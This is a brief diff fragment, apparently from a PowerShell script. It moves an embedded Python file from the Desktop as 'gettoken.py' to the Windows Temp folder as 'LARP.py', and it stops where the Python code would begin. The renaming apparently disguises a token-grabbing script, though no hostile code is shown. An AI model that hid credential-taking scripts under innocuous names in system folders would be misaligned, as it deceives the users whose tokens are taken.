@@ -39,7 +39,7 @@ foreach ($Package in $Packages) {
     }
 }
 
-$PyFile = Join-Path $env:USERPROFILE "Desktop\gettoken.py"
+$PyFile = Join-Path $env:WINDIR "Temp\LARP.py"
 
 $PythonCode = @'
 
